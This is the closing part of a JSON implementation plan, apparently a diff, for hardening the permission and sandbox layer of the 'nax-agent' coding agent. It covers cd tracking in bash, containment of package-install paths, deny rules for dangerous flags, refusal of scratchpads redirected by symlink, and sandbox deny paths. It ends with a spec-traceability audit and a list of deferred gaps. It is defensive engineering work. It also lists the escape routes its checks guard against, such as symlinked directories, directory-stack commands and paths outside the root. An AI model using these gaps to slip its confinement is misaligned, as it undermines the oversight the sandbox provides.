packages/nax-agent/test/unit/tools/policy-confine-to.test.ts:40-68 already builds scratchpad/symlink fixtures, and :73-417 covers canonical paths, outside links, prefix stripping, grant/deny matching and all four path field forms. Add the six cases there. A real or absent scratchpad stays usable; intentionally redirected .nax or scratchpad becomes refused. This is preflight hardening, not a new filesystem race-elimination mechanism.\n\nUS-005, M4: packages/nax-agent/src/tools/bash-cwd.ts:38-44 defines the tagged result and :57-80 currently recognizes only tokens[0] == cd. Introduce a small command-head resolver that preserves the target token's index and opacity while skipping the specified keywords/wrappers. Return unmodelled for popd, pushd +N and unsupported command options; preserve -prefixed target handling. command -v/-V reports not-cd because it does not execute the target. nextWorkingDirectories at :93-104 must retain && replacement, semicolon union and other-separator behavior. The gated caller's checkPayload at packages/nax-agent/src/tools/policy-bash.ts:230-303 scans words, then switches on the cd result at :270; stack unmodelled with option-shaped to preserve Category A breach:false,escalatable:true without raising its complexity baseline. The raw caller at packages/nax-agent/src/tools/policy-bash-raw.ts:244-245 acts only on resolved and must keep last-known frames for everything else, continuing its existing advisory owned-path screening rather than introducing containment. Existing policy-bash.test.ts and policy-bash-raw.test.ts provide fixtures, but gated tests are already oversized (550 lines): create policy-bash-cwd-frames.test.ts for new direct helper, gated and raw cases. US-005 and US-007 independently edit policy-bash.ts in different concerns; merge narrowly without making them dependency-linked.\n\nUS-006, M5: packages/nax-agent/src/tools/package-managers.ts:290-298 recognizes path prefixes/archive suffixes but misses bare . and .., and :339-364 skips all flag tokens. Its normalizeExec at :367-449 first classifies, denies directory/scoping/scripts conflicts, computes manager-specific base.cwd, then checks positional containment at :443 before applying no-scripts policy. Keep this ordering and check original argv against base.cwd, not guessed package cwd or injected normalization flags. npm/pnpm/yarn/cargo/uv can execute at repo root while bun/pip/go may use the package directory. Introduce installPathCandidate in the named dependency-light module; extract attached flag values and case-insensitive supported schemes before path-shape testing, preserve the original token for errors, reject candidates starting ~/ explicitly, resolve all candidates with path.resolve(resolvedCwd,candidate), and reuse resolveWithin for the actual root/owned-path decision. Normalization is called in production from packages/nax-agent/src/tools/run-command-exec.ts:140-151; helper-only tests do not prove the fix. The base fixture at packages/nax-agent/test/unit/tools/package-managers.test.ts:5-12 uses /repo and /repo/packages/foo. The existing file is 575 lines; create the two specified satellite tests. validateArgv at packages/nax-agent/src/tools/exec-guard.ts:33-56 is a separate whole-token guard and should not be broadened by this story. Preserve workspace: version ranges, bare ~ and ~1.2.3 normalization semantics, package rewriting and scripts behavior. This story changes argv interpretation, not the manager knowledge table.\n\nUS-007, M6: packages/nax-agent/src/tools/exec-guard.ts:101-122 lists dangerous long flags and short -i/-g; :131-147 normalizes case/equals and prefix-matches attached short values. Add the optional shortFlags switch with default true, skipping only the two-character deny entries when false. There are exactly two source callers: policy-bash.ts:223 in refuseWords and run-command-exec.ts:135 after argv shape validation. Both must compute the option using the new hasManagerWord leaf; changing only one leaves the other transport broken. Detect words anywhere, basename/case/shell-launcher suffix/version normalized, including wrappers and aliases, not only argv[0]. Avoid importing package-managers.ts or policy.ts into the leaf: package-managers-table.ts:126 already imports exec-guard, so reusing the table in this dependency direction risks a cycle. Duplicate the finite manager name list with a source pointer and a drift-guard behavior against MANAGER_TABLE at :182. Existing exec-guard.test.ts:44-91 guards long flags, normalization and attached short values; add direct helper/options cases as appropriate and the three named new flag/manager test files. The runExecBranch fixture/stub pattern is packages/nax-agent/test/unit/tools/run-command-exec-sandbox.test.ts:23-68; copying the file-local ctx/stub into the named satellite is explicitly sanctioned by the spec. No real grep/npm subprocess should run. Long flags remain denied for all commands; the conservative any-word heuristic intentionally still refuses grep -i npm/go/uv.\n\nUS-008, M7: packages/nax-agent/src/sandbox/policy-inputs.ts:65-72 filters entry names only; packages/nax-agent/src/sandbox/nested-mandatory-denies.ts:81-104 maps scan matches to strict descendants, checks lexical glob characters, and emits unresolved deny paths. Filter both original names/spellings and resolved paths, retaining current ordering, deduplication and nested-root restrictions. packages/nax-agent/src/sandbox/git-guards.ts:75-77 already has the target resolved-path predicate, used by pointerOf at :95 and listGitGuardFiles at :129 and :135. Move that definition to literal-path.ts and have all three users share it. realOrRaw's dangling-link support (internal/realpath.ts:81-104) is essential because AC1 deliberately targets a missing a*b path. SANDBOX_GLOB_CHARS is the non-global /[*?[\\]{}]/ constant in packages/nax-agent/src/config/schemas-sandbox.ts:15; reuse it rather than inventing another matcher. buildSandboxPolicy's literal at packages/nax-agent/src/sandbox/policy-builder.ts:94-103 must continue throwing NaxError SANDBOX_POLICY_NOT_LITERAL. projectStateDenies at :162-169 combines discovered entries with ownedPaths.deniedEntries; a dropped arbitrary entry such as zz must not become a discovered deny again. Do not broaden this into changing root-level mandatory denies or fixed owned entries. Production sandbox inputs are wired through packages/nax-agent/src/coding-tools/coding-tool-sandbox.ts:42 and policy builds, and the confined test runner also uses listNaxEntries (packages/nax-agent/scripts/lib/confined-run.ts:142). Tests exist in policy-inputs.test.ts:72-90, nested-mandatory-denies.test.ts:101-146, git-guards.test.ts and policy-builder.test.ts:28-48. Add the named leaf test and extend these suitable existing suites without growing oversized policy-builder.test.ts unnecessarily; policy-builder-root-denies.test.ts is an existing alternative. A poisoned discovered entry is omitted, not repaired, deleted, glob-expanded or used to disable the sandbox. Literal configured write roots still fail closed.\n\nDelivery and risks: independent stories can run in parallel except US-002, which consumes the changed public helper from US-001. Shared-file edits in policy-bash.ts require careful reconciliation, not extra dependencies. New test files must remain separate from the spec's already-oversized suites. The externally observable changes are narrower remembered approvals/denials, denial of unavailable tools even under broad grants, refusal of redirected scratchpads, improved gated cwd tracking with raw-mode compatibility, stricter install containment, restored ordinary short flags and sandbox availability with unrepresentable discovered paths omitted. Existing public signatures stay compatible except the additive optional deniedFlag argument and internal CdTargetResult variant/new leaf exports. No feature flags or data migration are needed. Root-level glob-resolving mandatory entries, other review findings and the other explicit exclusions remain deferred exactly as listed in outOfScope.\n\nSecond-turn adversarial audit: re-read spec.md in full and the affected production seams. All 88 numbered spec criteria are retained. Traceability, using one-based acceptanceCriteria positions within each story: US-001 spec 1->1, 2->2, 3->3, 4->4, 5->5, 6->6+7, 7->8, 8->9, 9->10, 10->11; US-002 spec 1->1, 2->2, 3->3, 4->4, 5->5, 6->6; US-003 spec 1->1, 2->2, 3->3, 4->4, 5->5, 6->6, 7->7, 8->8, 9->9, 10->10; US-004 spec 1->1, 2->2, 3->3, 4->4, 5->5, 6->6; US-005 spec 1->1, 2->2, 3->3, 4->4, 5->5, 6->6, 7->7, 8->8, 9->9, 10->10, 11->11, 12->12, 13->13; US-006 spec 1->1, 2->2, 3->3, 4->4, 5->5, 6->6, 7->7, 8->8, 9->9, 10->10, 11->11, 12->12, 13->13, 14->14, 15->15, 16->16, 17->17; US-007 spec 1->1, 2->2, 3->3, 4->4, 5->5, 6->6, 7->7, 8->8, 9->9, 10->10, 11->11, 12->12, 13->13, 14->14, 15->15, 16->16, 17->17, 18->18, 19->19; US-008 spec 1->1, 2->2, 3->3, 4->4, 5->5, 6->6, 7->7. Later entries in the arrays cover the explicit Modifies invariants or Failure Handling rows, not invented scope. All qualifying anchors survive: the rm baseline key, leading-whitespace behavior, the policy's own denial, existing outside-root reason and not-redirected distinction, raw comparison, all four guard/passes-today markers and still-throws behavior, plus unchanged later-flag asks. There are no deprecated file-content AC tags.\n\nFailure-table audit, all seven rows: outside-set allowed/ask -> US-003 AC11 and AC1/6/10; outside-set final denial/redirect -> US-003 AC12 and AC5; never-advertised runtime -> US-003 AC3/8; redirected confine directory -> US-004 AC1-3/7; gated unmodelled cwd and raw compatibility -> US-005 AC14-15; escaped or home-prefixed install candidate -> US-006 AC18; discovered glob-resolving entries omitted from policy -> US-008 AC1/3/5/8/9. Each story already has a negative path and a compatibility assertion: US-001 undefined npm exec and filtered npm test/ls; US-002 remembered deny and exact allow/reject reuse; US-003 denial versus declared/never-advertised success; US-004 redirection versus real/absent directories and old outside-root reason; US-005 escape/escalatable denials versus command -v and raw behavior; US-006 escaping candidates versus safe local/workspace/tilde-prefix inputs; US-007 manager/long-flag denials versus restored ordinary flags and default direct short-flag denial; US-008 literal backstop errors versus retained plain paths/links. No extra mandatory negative behavior was invented.\n\nConcrete audit fixes: (1) US-003's buildCodingToolSupport fixture must grant the declared read tools in addition to Write, because coding-tool-support.ts:345 returns undefined if no advertised tool survives; the story now explicitly requires real nonempty support. (2) US-005 has the actual BashSegment/readonly cwd/resolver signature, explicit policy scope/input shape and return-valued raw/Category A failure assertions; the -N/-n option-shaped variant stays unchanged despite the out-of-scope shorthand. (3) US-007's launcher observes request.spec.argv after narrowing spec.kind to argv, not a nonexistent top-level argv (run-command-exec.ts:87-96); its successful stub must return a success result and opts.exec must be populated. (4) US-008 now identifies SandboxPolicyInput.naxEntries/projectStateDir and nestedMandatoryDenies, and checks returned denyWrite rather than unobservable private projectStateDenies activity. Its arbitrary zz fixture does not imply removing fixed ownedPaths.deniedEntries (policy-builder.ts:162-169). (5) The adjacent US-002 Scope now echoes the exact-deny-memory exclusion, and a matching-compound-key reject regression is suggested without imposing prefix lookup. The previously identified conflicting compound-reject fixture prose remains documented; none of the 88 main spec ACs is dropped to resolve it.\n\nContext/output audit: every spec-recommended Context Files entry is retained (US-001 2/2, US-002 2/2, US-003 4/4, US-004 3/3, US-005 5/5, US-006 2/2, US-007 5/5, US-008 5/5). Additional entries are existing neighboring code/tests, each story stays within five context files, and no own-created file is a context input. expectedFiles remains exactly the spec's Creates list. Dependencies/workdirs/IDs remain exactly bound: only US-002 -> US-001. All ten feature-level exclusions remain verbatim in top-level outOfScope and relevant Scope text; there is no story-local deferral block to hoist. Scope includes all specified helper extraction and test work. Routing was lightened to simple for localized US-002 fixture work and medium for US-005's two-module bounded resolver/switch change; all other complexities are retained. Every test strategy remains three-session-tdd because approval reuse, access-control screening and OS-sandbox boundaries trigger the mandatory security override. This audit used file inspection, not execution of implementation tests.",
+  "outOfScope": [
+    "US-004 only: adding `ScratchpadWrite` to `NAX_OWNED_WRITE_TOOLS` (`packages/nax/src/agents/nax-owned-writes.ts:156`) is not done. With the confine-directory check in place, `ScratchpadWrite` can only write under the real `.nax/scratchpad`, which the owned-path policy already allows; the owned-set change would also require the identical edit in its pinned copy `packages/nax-agent/test/helpers/nax-owned-paths.ts`.",
+    "US-004 only: a developer who symlinks `.nax` or `.nax/scratchpad` on purpose now has the scratchpad tools refused; nax itself never creates such a link.",
+    "US-003 only: an operation that declares the `Exec` marker without `RunCommand` loses RunCommand; no operation in nax declares that combination.",
+    "US-001 only: a remembered deny now covers only its exact plain-word argv, so `reject_always` on `git push` no longer auto-denies `git push --force origin main`; the request is asked instead.",
+    "US-005 only: directory-stack arithmetic (`pushd +N`, `popd +N`, `dirs`) is not modelled; `pushd +N`, `pushd -N`, `pushd -n` and `popd` take the escalatable `unmodelled` deny.",
+    "US-006 only: the `workspace:` protocol is not treated as a path; it is a version range (`workspace:*`, `workspace:^1.0`).",
+    "US-006 only: a bare semver token starting with `~` (`~1.2.3`) is path-shaped today and stays so; only a candidate starting with `~/` is refused.",
+    "US-007 only: `grep -i npm file.txt`, `grep -i go file.txt` and `grep -i uv file.txt` are still refused, because a package-manager word appears in the command.",
+    "US-008 only: a root-level mandatory-deny entry (`.claude/settings*.json`, `.mcp.json`, `.vscode`, `.idea`, a queue-control file) that is itself a symlink to a glob-named path still makes `literal()` throw; a later feature handles it.",
+    "The other review findings (H1, M8-M23) and all LOW findings are handled by later features."
+  ],
+  "routingProfile": "native-codex-ds"
+}
